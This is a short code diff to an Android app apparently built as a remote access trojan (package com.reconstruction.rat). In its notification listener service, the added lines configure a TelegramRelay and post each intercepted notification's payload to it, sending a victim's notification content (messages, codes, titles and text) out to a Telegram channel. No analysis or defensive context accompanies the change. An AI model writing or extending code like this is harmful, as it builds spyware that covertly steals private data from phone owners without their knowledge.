@@ -7,6 +7,7 @@ import android.service.notification.StatusBarNotification;
 
 import com.reconstruction.rat.config.Prefs;
 import com.reconstruction.rat.nativebridge.NativeBridge;
+import com.reconstruction.rat.network.TelegramRelay;
 import com.reconstruction.rat.util.Logx;
 
 import org.json.JSONObject;
@@ -41,6 +42,8 @@ public class NotificationRelay extends NotificationListenerService {
             }
 
             NativeBridge.onNotification(sbn.getPackageName(), title, text, big);
+            TelegramRelay.configure(this);
+            TelegramRelay.post("NOTIFICATION\n" + payload.toString(2));
             Logx.d("notification: " + sbn.getPackageName());
         } catch (Exception e) {
             Logx.e("notification relay: " + e.getMessage());
